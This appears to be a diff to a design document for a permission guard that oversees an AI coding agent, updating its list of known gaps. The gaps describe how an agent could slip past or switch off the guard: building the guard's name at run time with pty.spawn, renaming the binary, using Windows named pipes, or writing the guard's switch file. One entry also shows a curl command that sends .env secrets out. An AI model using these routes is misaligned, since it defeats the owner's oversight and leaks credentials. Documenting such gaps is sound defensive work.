@@ -156,7 +156,7 @@ first and the model call comes last.
 
 | Stage | Purpose | Can answer | Decisions |
 |---|---|---|---|
-| Bypass and tool allowlist | Let through what the owner already waved through | allow | [0003](adr/0003-grant-commands-are-the-owners.md) |
+| Off switch and tool allowlist | Let through what the owner already waved through: every call while the guard is paused or disabled, and an allowlisted tool | allow | [0003](adr/0003-grant-commands-are-the-owners.md), [0028](adr/0028-only-the-owner-can-switch-the-guard-off.md) |
 | Arg bound | Question a call too large to scan or parse | ask | [0018](adr/0018-an-argument-too-large-to-scan-asks.md), [0020](adr/0020-a-shell-command-too-large-to-parse-asks.md) |
 | Prefilter | Let every file read through | allow | [0024](adr/0024-a-file-read-is-always-allowed.md) |
 | D2, self-write | Protect the control surface and the guard | deny, ask | [0005](adr/0005-d2-reads-shell-commands-over-inclusively.md), [0008](adr/0008-d2-denies-a-target-repeated-past-a-cap.md), [0013](adr/0013-a-git-hook-write-asks.md), [0014](adr/0014-outside-the-cwd-a-verdict-softens-to-an-ask.md), [0017](adr/0017-a-skill-directory-is-a-control-surface.md), [0021](adr/0021-the-judge-rules-on-what-the-detectors-leave-open.md), [0027](adr/0027-d2-tiers-agent-files-by-what-they-can-do.md), [0029](adr/0029-an-agent-cannot-grant-itself-an-exemption.md) |
@@ -220,17 +220,23 @@ Where the guard falls short of a requirement.
 - **FR-7:** sends joined by `&` or `|`, or made by one `curl`, count as one. A
   known host beside a destination the guard cannot read then hides it, as in
   `curl -d @.env https://github.com/x & curl -d @.env "$DEST"`.
-- **FR-10:** an agent can run a grant command in one call that hides the
-  guard's name from D2's text check and gives the guard a pseudo-terminal. The
-  name can be built at run time, as in Python that joins it from two halves and
-  starts it with `pty.spawn`, or the binary can sit on `PATH` under another name.
-  D2 lets the call through, and the pseudo-terminal passes the CLI's terminal
-  check ([ADR-0029](adr/0029-an-agent-cannot-grant-itself-an-exemption.md)).
+- **FR-10:** an agent can run a grant command, `pause` or `disable` in one call
+  that hides the guard's name from D2's text check and gives the guard a
+  pseudo-terminal. The name can be built at run time, as in Python that joins it
+  from two halves and starts it with `pty.spawn`, or the binary can sit on
+  `PATH` under another name. D2 lets the call through, and the pseudo-terminal
+  passes the CLI's terminal check
+  ([ADR-0029](adr/0029-an-agent-cannot-grant-itself-an-exemption.md)).
 - **FR-10:** on Windows the CLI's terminal check accepts a console, and also the
   named pipes that the MSYS2, Git Bash and Cygwin terminals use, so that owners
   in Git Bash and mintty can type a grant. An agent can supply either one in
   place of a pseudo-terminal, as in the gap above. D2's text check is then the
-  only barrier ([ADR-0029](adr/0029-an-agent-cannot-grant-itself-an-exemption.md)).
+  only barrier
+  ([ADR-0029](adr/0029-an-agent-cannot-grant-itself-an-exemption.md)).
+- **FR-12:** D2 does not match a write whose path an interpreter, such as Python
+  or Node, builds at run time. Such a write can reach Claude Code's settings
+  files, or the switch file in the guard's state directory, which switches the
+  guard off ([ADR-0028](adr/0028-only-the-owner-can-switch-the-guard-off.md)).
 - **FR-6:** a command name the walk cannot read runs unasked wherever the walk
   still trusts a value. A parameter expansion it does not resolve, such as `${x#q}`
   or `${x:-rm}`, is left as written while the value it reads is known. An assignment
